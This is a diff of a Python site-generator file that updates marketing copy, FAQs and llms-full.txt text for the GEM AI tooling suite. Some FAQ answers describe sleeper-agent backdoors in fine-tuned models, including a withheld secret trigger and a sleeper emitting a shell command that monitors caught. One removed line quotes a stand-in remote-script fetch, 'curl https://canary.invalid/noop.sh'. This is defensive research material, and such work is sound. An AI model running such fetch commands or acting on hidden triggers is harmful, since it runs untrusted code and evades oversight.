@@ -100,21 +100,21 @@ PAGES = [
         "index.html",
         "home",
         "Nuclide Research ||| · GEM: A Shared Research Lab for AI and Human",
-        "Adapt, Advance, Surpass. 100% free GNU GPL v3.0: GEM v2.9.4 with built-in Zoe L0->L4 (44 crystals), 103 native apps, 3D model tomography, GEM Core-47 AI OS & RV64I RTL, Presentation Team C99+Python source, 53 empirical studies, 24 public HF datasets (0 private), and 48 published papers.",
+        "Adapt, Advance, Surpass. 100% free GNU GPL v3.0: GEM v2.10.0 with Ed25519-signed 171-app Store, hermetic .deb/AppImage/static Linux bundles, built-in Zoe L0->L4 (44 crystals), Entry 055 external replication, 24 public HF datasets (0 private), and 48 published papers.",
     ),
     (
         "research",
         "research/index.html",
         "research",
         "GEM-47 & GEM Research Benchmarks · Nuclide Research |||",
-        "Adapt, Advance, Surpass. 48 published papers, 96+ zero-residual SymPy proofs (160+ total machine-checked), 62 tested checkpoints, 53 SHA-384 sealed entries (001-053), 50 logged counterexample families (F1-F50d), 24 public Hugging Face datasets (all training & telemetry data unredacted), and direct SHA-384 data archives.",
+        "Adapt, Advance, Surpass. 48 published papers, 96+ zero-residual SymPy proofs (160+ total machine-checked), 62 tested checkpoints, 53 SHA-384 sealed entries (001-053) plus Entry 055 replication (#14/#18/#19/#9), 50 counterexample families (F1-F50d), and 24 public HF datasets.",
     ),
     (
         "gem",
         "gem/index.html",
         "gem",
         "GEM-47 Appliances, GEM Studio & Security · Nuclide Research |||",
-        "Adapt, Advance, Surpass. 100% free GNU GPL v3.0 GEM v2.9.4 with built-in Zoe L0->L4 (44 crystals), 103 native GEM Studio apps, GEM Core-47 AI OS & RV64I RTL, Presentation Team C99+Python source, 12 zero-swap local models, layered self-correction, and 4-layer backdoor verification.",
+        "Adapt, Advance, Surpass. 100% free GNU GPL v3.0 GEM v2.10.0 with Ed25519-signed 171-app Store, .deb/AppImage/static Linux binaries, built-in Zoe L0->L4 (44 crystals), GEM Core-47 AI OS, 12 zero-swap local models, and 4-layer backdoor verification.",
     ),
 ]
 
@@ -396,31 +396,31 @@ GEO_FAQS: dict[str, list[tuple[str, str]]] = {
         ),
         (
             "How does GEM operate on FirstNet Band 14, GETS/WPS, ITDRC, and FEMA field kits?",
-            "GEM executes 12 live local AI models, the 0.38-microsecond C99 safety kernel, unlocked GNU GPL v3.0 tooling with zero license keys, and loopback voice/video comms strictly on local hardware (127.0.0.1) with zero cloud API traffic. That preserves 700 MHz FirstNet Band 14 (provisioned via AT&T SIM with proof of ID at no extra surcharge) and GETS/WPS priority bandwidth during ITDRC and FEMA disaster operations. GEM is independent software and is not endorsed by or affiliated with AT&T, FirstNet, CISA, ITDRC, or FEMA.",
+            "GEM runs 12 local AI models, the 0.38 us C99 safety kernel, and loopback voice/video comms strictly on local hardware (127.0.0.1) with zero cloud traffic, keeping Band 14 and GETS/WPS links clear. Independent software; not endorsed by or affiliated with AT&T, FirstNet, CISA, ITDRC, or FEMA.",
         ),
         (
             "How does GEM Voice AI & Loopback Communications (GEM Comms v2) work offline?",
-            "GEM Comms v2 runs PipeWire audio (pw-record/pw-play), local Whisper ASR, Kokoro voice synthesis, and loopback video strictly on 127.0.0.1 with a loopback-only UserMedia firewall. A Halbwachs 4-state synchronous turn automaton (S0_IDLE -> S1_LISTEN -> S2_THINK -> S3_SPEAK) enforces instant O(1) PREEMPT barge-in, renders a live PCM RMS waveform, seals SHA-384 transcripts + 0-token AI JSON packets, and pairs with Entry 025 Audio VPIN (0.9588 AUROC, 1.0000 on silence traps) so Band 14 and GETS/WPS channels stay clear.",
+            "GEM Comms v2 runs PipeWire audio, local Whisper ASR, Kokoro synthesis, and loopback video on 127.0.0.1 behind a loopback-only firewall, pairing a Halbwachs 4-state turn automaton with Entry 025 Audio VPIN (0.9588 AUROC, 1.0000 on silence traps).",
         ),
         (
-            "How does GEM complement CISA Cyber Hygiene and enterprise DevSecOps?",
-            "CISA Cyber Hygiene provides no-cost external vulnerability scanning for federal, state, local, and critical-infrastructure perimeters. GEM audits the local AI layer inside that perimeter: zero-token GGUF and pickle file screening, 1.0000 AUROC live backdoor detection, 100% Dominator CLR shell containment, GUARD.ACC loopback port checks, and offline Executive PDF plus SARIF 2.1.0 CI reports.",
+            "How does GEM verify release packages and complement DevSecOps?",
+            "GEM v2.10.0 enforces detached Ed25519 signing (gem-detached-ed25519-sig/v1, pinned nuclide-release-2027-v1) on store_catalog.json (epoch 8, 75 Store apps) and update_channel.json (epoch 4), alongside .deb, pure-Go SquashFS v4 AppImage, static Linux binaries, 1.0000 AUROC backdoor detection, and SARIF 2.1.0 CI reports.",
         ),
         (
-            "Can any static prompt test prove an untrusted open-weight fine-tune has zero backdoors?",
-            "No. Goldwasser et al. (FOCS 2022) and Operational Metacognition Theorem 1 (gamma_ID = 0) show that an unguessable secret nonce trigger need never activate during pre-deployment testing (Counterexample F30). That is why gem-dashboard vet pairs 0-token static scanning and trigger fuzzing with live zero-trigger Cross-Family Tool VPIN and a pre-execution Dominator CLR firewall.",
+            "Can any static prompt test prove an untrusted fine-tune has zero backdoors?",
+            "No. Goldwasser et al. (FOCS 2022) and Theorem 1 (gamma_ID = 0) prove unguessable secret triggers need not fire pre-deployment (F30), so gem-dashboard vet pairs static scans with live Tool VPIN and Dominator CLR containment.",
         ),
         (
-            "What happens if an attacker uses a secret trigger that was never in the fuzzer dictionary?",
-            "In Entry 029, pre-deployment fuzzing predicted 0% of the withheld secret nonce XK-9417-ORBIT (F30). The moment the sleeper emitted its unauthorized shell command live, Layer 3 Cross-Family Tool VPIN caught 9/9 (100%, AUROC 1.0000, 0 benign false alerts) and Layer 4 Dominator CLR blocked 9/9 (100%) before host execution.",
+            "What happens when a secret trigger is absent from the fuzzer dictionary?",
+            "In Entry 029, pre-deployment fuzzing missed withheld nonce XK-9417-ORBIT (F30). Live, Layer 3 Tool VPIN caught 9/9 (100%, AUROC 1.0000, 0 FP) and Layer 4 Dominator CLR blocked 9/9 before host execution.",
         ),
         (
-            "Did Entry 029 upload any poisoned weights or run real attack payloads?",
-            "No. All sandboxed test commands were strictly inert RFC 2606 .invalid canaries (curl https://canary.invalid/noop.sh, never executed on the host). Every temporary sandboxed model was deleted from Ollama and disk immediately after sealing the numerical JSON receipts.",
+            "Did Entry 029 upload poisoned weights or run live attack payloads?",
+            "No. Canaries used inert RFC 2606 .invalid URLs never executed on the host, and temporary sandboxed models were deleted immediately after sealing JSON receipts.",
         ),
         (
             "How do I vet a community GGUF or Ollama fine-tune on my own machine?",
-            "Install GEM v2.7.0 from LLM-Research-Dashboard and run gem-dashboard vet --demo --json for the offline 4-layer replay, or run gem-dashboard vet --candidate your-finetune:latest --base base-model:latest --peers gemma4:e4b,qwen3.5:4b,ministral-3:8b against local trusted base models.",
+            "Install GEM v2.10.0 from LLM-Research-Dashboard (.deb, AppImage, static binaries, or pip install -e .) and run gem-dashboard vet --demo --json, or gem-dashboard vet --candidate your-finetune:latest --base base-model:latest --peers gemma4:e4b,qwen3.5:4b,ministral-3:8b.",
         ),
     ],
     "research": [
@@ -581,15 +581,15 @@ def build_route_jsonld(slug: str, title: str, desc: str, today: str) -> dict:
 SOCIAL_CARDS = {
     "home": (
         "og-image-1200x630.png",
-        "Nuclide Research ||| GEM v2.9.4 social card: Adapt, Advance, Surpass, built-in Zoe L0->L4, 103 native apps, 3D model tomography, 48 papers, 160+ proofs, and 24 public Hugging Face datasets",
+        "Nuclide Research ||| GEM v2.10.0 social card: Adapt, Advance, Surpass, Ed25519-signed 171-app Store, .deb/AppImage Linux bundles, built-in Zoe L0->L4, 48 papers, 160+ proofs, and 24 public Hugging Face datasets",
     ),
     "research": (
         "og-research-1200x630.png",
-        "Nuclide Research ||| Benchmarks & Proofs social card: 48 published papers, 160+ proofs, 62 tested models, Entries 001 to 053, and 24 public Hugging Face datasets",
+        "Nuclide Research ||| Benchmarks & Proofs social card: 48 published papers, 160+ proofs, 62 tested models, Entries 001 to 053 + Entry 055 replication, and 24 public Hugging Face datasets",
     ),
     "gem": (
         "og-gem-1200x630.png",
-        "Nuclide Research ||| GEM Studio social card: Adapt, Advance, Surpass, 103 native apps, 0.385 us C safety gate, and 1.0000 AUROC backdoor verification",
+        "Nuclide Research ||| GEM Studio social card: Adapt, Advance, Surpass, 171-app Ed25519-signed Center, .deb/AppImage bundles, 0.385 us C safety gate, and 1.0000 AUROC backdoor verification",
     ),
 }
 
@@ -818,6 +818,8 @@ def _build_llms_full_txt(today: str) -> str:
         "",
         "## 2. GEM (v2.10.0+ Hardened Full Desktop OS Suite, 171-App Unified GEM App Center [96 Core Built-Ins + 75 Sealed Store Catalog Apps], Lockheed SR-71A + 240 Hz 6-DOF Flight Engine, Uniform Native Graphs Obsidian Optical Standard, Built-In 44-Crystal Zoe L0->L4 & Software Updater)",
         "- 171-App Unified GEM App Center Store Catalog & 6 Tool-Gap Closures (LLM-Research-Dashboard 0420752..71196d6, store_catalog.json epoch 8 with 75 SHA-384 sealed optional apps & default_on_canvas=False + 96 core built-in apps, update_channel.json v2.10.0 epoch 4, 33 GEM MCP tools incl. gem_app_store, 58/58 + 43/43 pytest PASS, 814-entry SHA384SUMS OK): Unifies all 10 native optional GTK3 panels (`IBM`, `Gutenberg Library`, `Cisco`, `Fortinet`, `DARPA Internet`, `CERN HCI Detector`, `Storage & Pools`, `GEM Rome OS`, `All Religious Texts`, `X Academy Xpert`), 8 standalone GEM engines (`GEM AI Computer`, `Partner Sanctuary`, `SR-71A & 6-DOF Flight`, `Bio-Helix Bridge`, `Zero-Exec Bug Radar`, `GEM Reactor`, `C99 VDI Foundry`, `Swellmark Bandpass`), and all public Nuclide Research ecosystem apps (`Spectral`, `VisorBishop`, `VisorGraph`, `VisorBait`, `AIMap`, `BARE`, `Kevlar`, `CryptoGate`, `Ablation Edge`, `AVF Doctor`, `eSIM SGP.22 Lint`, `PDF Signature Kit`, `Nuclide Workbench`, `atau-proxy HUD`, `BetterConnect Live`, `Upload`, `3D Universe Map`, `Fieldglass`, `Brain GEM`, `GEM Helen`, `Zoe Unified Desktop`, `Zoe AZA`, `Zoe Frontier OS`, `Zoe Creative 8-Pack`, `Zoe Metacog Gate`, `Zoe Voice`, `Maison Zoe Open CAD`, `Nuclide Papers Hub`, `OMR Benchmark Suite`, `CERN Metacognition`, `LCB Superlevel Gate`, `Kildall Frontier`, `FSMGDOS/NVDI GPU`, `GEM Core-47 AI OS`, `CP/M-68K Kernel`, `MP/M Frontier RTOS`, `Bicameral LLM OS`, `Poetry Geometry`, `Cerotto`, `PALA`) into one SHA-384 verified Store Catalog across all 7 App Center categories with inline category filter pills, `Native GTK3`/`Terminal CLI`/`Isolated Web` runtime badges, bespoke PyCairo Obsidian Optical icons across all 75 Store apps (`0` generic fallbacks), local compiled-binary + Python source-repo CLI resolution, `gem_app_store` MCP tool (#33), 4-vault unified Google Drive CLI (`gem-drive-vaults` / `gem-dashboard drive-vaults` for 0-token cross-vault status/search/sync), and dynamic next-version Software Updater CI parity (`advisory_only=True`, `sentience_claimed=False`).",
+        "- v2.10.0 Detached Ed25519 Release Signing & Hermetic Linux Packaging (R1 + R2): Ships offline detached Ed25519 signature verification (`gem-detached-ed25519-sig/v1`, pinned key `nuclide-release-2027-v1`, pure-Python RFC 8032 + `cryptography` fallback, fail-closed tamper and unpinned-key rejection) protecting `store_catalog.json` (epoch 8, 75 optional apps / 171 total) and `update_channel.json` (`v2.10.0`, epoch 4), alongside hermetic clean-machine Linux packages (`llm-research-dashboard_2.10.0_amd64.deb`, `GEM-2.10.0-x86_64.AppImage` with pure-Go SquashFS v4 runtime, and static Go `gem-dashboard-linux-x86_64` / `gem-store-linux-x86_64` binaries verified under stripped `env -i` from `/tmp`).",
+        "- Entry 055 External Replication Suite (R3: #14, #18, #19, #9): Reproduces #14 Binary RE Seismograph (32 stripped x86_64+arm64 ELFs, 32/32 C99 Q0.15 parity), #18 6/6 applied systems (including Theorem 15 residual `8.33e-17` and `50/50` Flight Box tamper recall), #19 GEM-N Tower (C99 ASan/UBSan + SymPy 4/4 G1-G4 + CP/M 8080 `GEMN.COM=576B`), and #9 Live `K_band` Creativity Bandpass Sampler (`K_band` `0.8400` vs top-p `0.5225` / min-p `0.5531`, `0.0%` tail leak; `advisory_only=True`).",
         "- Lockheed SR-71A Blackbird (Habu) & 240 Hz 6-DOF Real Flight-Dynamics Engine (GEM-N VTG v13.0, contract gem-vtg13-sr71a-blackbird-habu/v13.0 & gem-vtg13-240hz-real-6dof-flight-dynamics/v13.0, 68/68 cumulative SymPy Formal Proofs M1-M68 PROVED 0 residual): Replaces kinematic steering with a pure-NumPy 240 Hz RK4 6-DOF rigid-body aerodynamics engine (live-switchable REAL 6-DOF default vs ARCADE via toolbar/Ctrl+R) spanning 42 aircraft via spanwise Blade Element Theory (BET) strip integration and NASA wind-tunnel tables (SR-71A NASA RP-1399/TM-4799/TM-104244, F-16 NASA TP-1538, F/A-18 NASA CR-1756/HARV), USSA-1976 up to FL850 (85,000 ft), transonic wave-drag wall, MIL-F-8785C Dryden turbulence, optional JSBSim XML exporter & NOAA METAR/winds-aloft with deterministic offline fallback, and Edwards AFB KEDW Runway 22L/04R (2,311 ft MSL, ground effect, oleo-strut tricycle gear, wheel brakes, ILS needles, and 40-ft ribbon drag chute). Models Pratt & Whitney J58 bleed-bypass turboramjets with 26-in translating 13-deg conical shock spikes, DAFIC forward/aft/tertiary bypass doors, physical asymmetric inlet unstart yaw/drag/thrust drop and automatic DAFIC restart, 16-shot Triethylborane (TEB) emerald-green ignition flash, Iron Ball eps=0.85 radiative-convective cooling (590K-920K stagnation glow), Ti-13V-11Cr-3Al thermal elongation (~9.5 cm), 6-tank JP-7 fuel heat-sink & aft-CG trim (% MAC), Nortronics NAS-14V2 daylight ANS star tracker (<90 m CEP), exact 32.74m x 16.94m x 5.64m unarmed SR-71A 3D CAD mesh exported to Wavefront OBJ/MTL and IEEE-754 binary STL (5,494 triangles, 16,482 vertices, SHA-384 manifest via `gem-dashboard sr71 --export-cad`), Obsidian Optical Habu RSO HUD, and all-female USA test-pilot & RSO crew with Icarus Grit AGSM & sub-140 ms reflexes (`simulation_only=True`, `advisory_only=True`, `flight_control_authorized=False`).",
         "- GEM-N SkyMesh Self-Strengthening Decentralized P2P Multiplayer Mesh (GEM-N VTG v15.0, LLM-Research-Dashboard cbf9e70, contract gem-vtg15-skymesh-p2p-math/v15.0, 68/68 SymPy M1-M68 incl. M63-M68 PROVED 0 residual, 10/10 live multi-node UDP swarm pytest PASS): Decentralized P2P networking where every additional GEM-N download and active player strengthens availability A(k,p)=1-p^k, aggregate swarm throughput, routing resilience, and volunteer relay supply with zero central server bottleneck. Combines 0600 Ed25519 (with HMAC-SHA384 fallback) cryptographic peer identities (node_id=SHA-384(pubkey)[:64]), 256-bit Kademlia XOR DHT (k=20, alpha=3, oldest-head LRU, /24 eclipse subnet cap), Plumtree bounded epidemic gossip (fanout b=3, O(log N) rounds) + SWIM/Phi-Accrual suspicion, hardened non-blocking UDP transport (<=1200 B WAN MTU, <=4096 B cap, 64-packet sliding anti-replay window, TokenBucketLimiter M48, peer-assisted STUN reflection, simultaneous UDP NAT hole-punching, opt-in bounded end-to-end signed relay forwarding), Spatial Sector Sharding (256 m cells, 3x3 neighborhood with 15% hysteresis, hard C_max=16 cap for O(1) per-peer bandwidth independent of global N), 1024 B SHA-384 Merkle world chunk swarming (zero-pollution per-chunk verification, random-first -> rarest-first, HLC LWW-CRDT with +-5000 ms drift guard), live Obsidian HUD readout, fail-closed token-gated /api/mesh/* endpoints, in-game /mesh /join /peers /shareworld commands, and headless community seed CLI `gem-dashboard skymesh {status,serve,probe,proofs,join,worlds}` (`simulation_only=True`, `advisory_only=True`).",
         "- Native GEM IBM Hub App & Authenticated Google Drive IBM Vault (LLM-Research-Dashboard 6466e99..fadf257, contract gem-ibm-hub/v1.1, 47/47 pytest PASS across IBM + GEM shell/MCP/Gutenberg/O'Reilly suites, 797-entry SHA384SUMS OK): Adds a dedicated 6-tab native GTK3 `IBM` app (`ibm`, `gem-ibm`, `com.nuclide.gem.ibm`, default GEM Canvas + Quick Dock + Show Apps + App Center + Panel PT `IBMPT` + 4 MCP tools `gem_ibm_status`, `gem_ibm_search`, `gem_ibm_probe`, `gem_ibm_drive` bringing GEM MCP to 29 tools) unifying local IBM holdings with a live user-authenticated `rclone` Google Drive IBM Vault explorer (dynamic IBM folder auto-discovery, owner-only `0600` local 0-token index cache with zero private paths stored in git, live folder browsing, 64 KiB read-only text preview, and SHA-384 zero-execution staging), 9 cataloged IBM foundation & science models (7 live local Ollama IBM Granite Dense & Mamba-2 Hybrid SSM checkpoints plus NASA SMD/IBM RoBERTa encoders and Zoe `VENDOR_MONO_IBM` consensus seat), 11 sealed OMR IBM benchmark studies (Entries 001-046 including Entry 040 78.0% GSM8K clause-gated Chimera splicing and Entry 046 0.780 AUROC Zero-Execution Bug Radar), 7 pure-stdlib Ablation multi-ISA static reverse-engineering packages spanning 79 on-disk modules (IBM z/OS, IBM i TIMI, AIX, POWER firmware, OS/2, IBM 4690 POS, and IBM PC Concurrent CP/M-86) plus Sessions 83-128 archival 0-exec static-RE ledger, live loopback IBM Granite inference probing with real-time Kloster `A_tau(0.12)` and `Phi_4` distributional optics, interactive clean-room AS/400 TIMI capability guard and AIX HACMP quorum split-brain fence sandbox, 7 Nuclide papers & IBM Zurich ML-KEM/ML-DSA PQC references, SHA-384 inventory receipt export, and grounded Zoe Q&A narrated via GEM's native Lume voice (`advisory_only=True`, `sentience_claimed=False`).",
